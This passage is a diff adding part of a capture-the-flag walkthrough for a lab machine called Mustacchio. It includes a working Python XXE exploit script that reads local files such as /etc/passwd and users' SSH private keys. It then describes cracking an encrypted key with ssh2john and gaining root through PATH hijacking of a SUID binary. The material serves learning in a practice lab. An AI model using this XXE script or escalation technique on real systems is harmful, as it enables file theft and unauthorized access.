@@ -260,3 +260,187 @@ When we intercept the request, we see this
 Our URL-encoded XML structure is being sent via an XML parameter.
 
 Here's the Python 3 script so you can run it:
+
+```python
+#!/usr/bin/python3
+
+import requests
+import os
+import urllib.parse
+import urllib.request as urllib2
+import http.cookiejar as cookielib
+import re
+
+
+def filtrar_br_a_p(entrada: str) -> list[str]:
+    patron = r"<br\b[^>]*>(.*?)(?:<p\s*/?>|</p>)"
+
+    coincidencias = re.findall(patron, entrada, flags=re.DOTALL | re.IGNORECASE)
+
+    return [dato.strip() for dato in coincidencias if dato.strip()]
+
+
+session = requests.Session()
+
+os.system("clear")
+
+print("[*] Enter the machine's IP address\n")
+address = input("")
+url_xxe = f"http://{address}:8765/home.php"
+url_login = f"http://{address}:8765/auth/login.php"
+
+print("\n[*] User: \n")
+user = input("")
+print("\n[*] Password:\n")
+password = input("")
+print("\n[*] Logging in\n")
+
+data_form = {"user":f"{user}", "pass":f"{password}", "submitted":"1"}
+
+r = session.post(url_login, data = data_form)
+
+
+if r.status_code == 200:
+	print("[*] Logged In\n")
+	cookies_login = session.cookies.get("PHPSESSID")
+	print("[+] Displaying session cookies: ", cookies_login)
+else:
+	print("[*] Error")
+	exit()
+
+while True:
+
+	print("\n[*] Enter the directory\n")
+	path = input("")
+
+	print("\n[*] Sending a payload\n")
+
+	data_xxe = f"""<?xml version="1.0" encoding="UTF-8"?>
+	<!DOCTYPE data [
+    	<!ENTITY xxe SYSTEM 'file://{path}'>
+	]>
+	<comment>
+  		<name></name>
+  		<author></author>
+  		<com>&xxe;</com>
+	</comment>"""
+
+	urllib.parse.quote_plus(data_xxe)
+	session_xxe = {"PHPSESSID":cookies_login}
+	r = requests.post(url_xxe, data={"xml": data_xxe}, cookies = session_xxe)
+	print(
+    	re.sub(
+        	r"<input.*?</h3>", "", "\n".join(filtrar_br_a_p(r.text)), flags=re.DOTALL
+    	).strip()
+	)	
+```
+
+Okay, using my code, we can verify that we can view directories such as /etc/passwd
+
+![](/writeup_mustacchio/exploitig-xxe.png)
+
+Looking at the /etc/passwd file, we see two existing users: barry and joe
+
+Let's see if any of these have their private key so we can connect
+
+![](/writeup_mustacchio/id-rsa-barry.png)
+
+Come on! We have Barry's private key.
+
+Just to be on the safe side, let's see if Joe has it on display too
+
+![](/writeup_mustacchio/id-rsa-joe.png)
+
+This guy really knows his stuff when it comes to security.
+
+So, what do we do now? We log in, obviously, like this:
+
+![](/writeup_mustacchio/connecting-to-server.png)
+
+And finally, we do this:
+
+```python
+chmod 600 id_rsa
+```
+
+Now all we have to do is log in and wait
+
+![](/writeup_mustacchio/encrypted-rsa.png)
+
+Oh no, Barry encrypted his private key with a password.
+
+That's no problem for us; we'll crack it this way
+
+![](/writeup_mustacchio/cracking-id-rsa.png)
+
+We'll use the ssh2john tool to extract the hash of barry's private key and then try to crack it
+
+![](/writeup_mustacchio/passig-hash-to-textpng.png)
+
+That's it! We managed to crack his private key.
+
+![](/writeup_mustacchio/crack-finally.png)
+
+Now let's try to connect to the machine using your private key
+
+![](/writeup_mustacchio/connect-to-ssh.png)
+
+Great, we're in!
+
+Now let's look at the user.txt file
+
+![](/writeup_mustacchio/user-txt.png)
+
+All right, now it's time to elevate our privileges to root.
+
+I started by checking to see if we had any assigned privileges, but there weren't any.
+
+![](/writeup_mustacchio/checking-privileges.png)
+
+Let's list the SUID binaries 
+
+![](/writeup_mustacchio/listing-suid.png)
+
+Well, we see something interesting in the “joe” folder—let's see what it is.
+
+![](/writeup_mustacchio/checking-suid-joe.png)
+
+Hmm, it's a compiled binary; let's try to see the readable strings using the  `strings`  command
+
+![](/writeup_mustacchio/strings-live-log.png)
+
+It appears to be a live Nginx log event analyzer; let's see how we can inject a command
+
+![](/writeup_mustacchio/testing-suid.png)
+
+If we take a closer look and run the  `strings`  command on the file again, we can see that it performs a  `tail`  operation on the Nginx log files.
+
+![](/writeup_mustacchio/tail.png)
+
+This could be a fatal error, since the full path to the binary is not specified; its default path is /usr/bin/tail, but this is not specified in the compiled binary.
+
+If we want, we can analyze the relevant file using Ghidra.
+
+All right, to exploit this binary, we can use a technique called “Path Hijacking.”
+
+It is a hijacking of the path that we control or modify for our own benefit
+
+First, in the tmp folder, we'll create a file named “tail” and add the following content to it:
+
+![](/writeup_mustacchio/testing-path.png)
+
+Next, we'll grant it execute permissions since it's a Bash script that will spawn a Bash shell for us.
+
+And finally, we'll add the /tmp directory to our PATH variable
+
+![](/writeup_mustacchio/exporting-tmp.png)
+
+Whenever we encounter this type of situation when exporting the path where we created the malicious binary, we must place it first in the entire path
+
+This is because the system scans our environment variable for the first match of the binary in question
+
+And finally, we run the SUID binary
+
+![](/writeup_mustacchio/root.png)
+
+And as we can see, we've run the binary and are now root—congratulations!
